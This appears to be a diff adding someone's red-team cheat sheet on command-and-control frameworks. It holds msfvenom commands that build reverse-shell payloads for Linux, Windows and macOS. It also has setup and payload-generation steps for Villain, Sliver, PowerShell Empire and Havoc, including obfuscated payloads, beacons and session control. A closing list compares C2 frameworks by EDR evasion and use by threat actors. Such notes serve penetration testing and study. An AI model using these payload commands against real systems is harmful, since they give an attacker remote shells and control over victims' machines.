@@ -1,0 +1,103 @@
+#msfvenom
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f elf -o shell.elf
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=“Your IP” LPORT=4444 -f exe -o Payload.exe
+msfvenom -p osx/x64/shell_reverse_tcp LHOST=<Your_IP> LPORT=4444 -f macho -o payload.macho
+
+#villain
+https://github.com/t3l3machus/Villain/blob/main/README.md
+python3 -m venv venv
+source venv/bin/activate
+pip install -r requirements.txt
+sudo apt update&&sudo apt install gnome-terminal
+python3 villanib.py = help generate
+generate payload=windows/reverse_tcp/powershell lhost=eth0 encode
+generate os=windows lhost=eth0 obfuscate
+sessions
+shell 19389214-2444e223-134244
+
+#Sliver
+https://github.com/gsmith257-cyber/better-sliver
+./sliver-server = help,update
+generate --help
+generate --os windows --arch 64bit --mtls 192.168.100.214 -s /opt/temp
+generate beacon --http ip --save /tmp
+beacons
+use id = info,help
+jobs http,mtls
+sessions = sessions --kill-all
+sessions -i e188d67f
+#apt install sliver
+
+#PowerShell Empire
+https://github.com/EmpireProject/Empire
+apt install powershell-empire 
+usename=empireadmin
+pass=password123
+powershell-empire -h
+powershell-empire server = listeners = http,Lip,P9001
+
+
+#Havoc
+https://github.com/HavocFramework/Havoc
+https://havocframework.com/docs/installation
+cd Teamserver
+./teamserver server --profile ./profiles/http_smb.yoatl
+cd client = ./Havoc
+
+Popular C2 Frameworks
+Framework	Notes
+Cobalt Strike	Commercial, widely used, full-featured, often mimicked
+Sliver	Open-source, great for Red Teaming and EDR evasion
+Mythic	Modular, supports multiple programming languages and agents
+Empire	Powershell-based, legacy but still used
+Brute Ratel	Focuses on EDR evasion and stealth
+Merlin, Covenant, Havoc	Other community-developed options
+
+Specialized / Niche C2s
+Merlin → Cross-platform, Go-based lightweight C2.
+Koadic (COM Command & Control) → "JScript RAT," fileless techniques.
+PoshC2 → Focused on PowerShell, Python3 backend, strong automation.
+DeimosC2 → Cross-platform, supports HTTP/2, gRPC.
+
+Commercial & Advanced Threat Actor Favorites
+1) Cobalt Strike (💰 Commercial, but heavily pirated)
+Industry standard for red teams.
+Stealthy Beacon payloads, powerful Malleable C2 profiles.
+Still widely abused by APTs and ransomware gangs.
+
+2) Brute Ratel C4 (BRC4)
+Commercial, considered next-gen Cobalt Strike.
+Strong EDR/AV evasion, heavily used by advanced threat actors.
+
+3) NetSPI’s SilentTrinity
+Uses IronPython and C# for execution.
+Multi-language implant support.
+More of a niche tool but very flexible.
+
+
+Top Open-Source & Popular C2 Frameworks
+1) Sliver
+Modern, open-source, cross-platform C2 (Go-based).
+Supports mTLS, WireGuard, HTTP(S), DNS, TCP, QUIC, etc.
+Very stealthy, often compared to Cobalt Strike.
+Supports cross-platform implants (Windows, Linux, macOS, Android).
+
+2) Mythic
+Web-based, extensible, open-source C2 (Python backend).
+Strong focus on modularity, supports multiple payload types.
+Great for red teams who need a customizable UI and plugin system.
+
+3) Havoc
+Newer, modern GUI-based red team framework.
+Powerful obfuscation, EDR bypass features, dynamic PE/ELF loaders.
+Considered an alternative to Cobalt Strike.
+
+4) Empire (PowerShell Empire)
+Python + PowerShell-based post-exploitation framework.
+Focus on Windows domain environments, privilege escalation, lateral movement.
+Still used for Active Directory-heavy operations.
+
+5) Covenant
+.NET-based, cross-platform C2 framework.
+Web-based interface, integrated with Sharp tools.
+Often used in AD pentests.
